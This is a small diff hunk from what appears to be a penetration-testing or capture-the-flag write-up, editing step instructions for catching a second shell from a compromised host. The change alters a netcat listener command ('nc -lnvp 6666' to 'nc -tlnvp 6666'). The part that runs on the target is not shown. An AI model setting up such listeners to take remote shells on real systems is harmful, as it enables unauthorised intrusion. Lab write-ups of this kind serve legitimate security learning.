@@ -3,7 +3,7 @@ For step 5 I decided to take it one step further and create another shell rather
 
 1. start netcat on your box
 ```
-nc -lnvp 6666
+nc -tlnvp 6666
 ```
 
 2. back on the compromised host
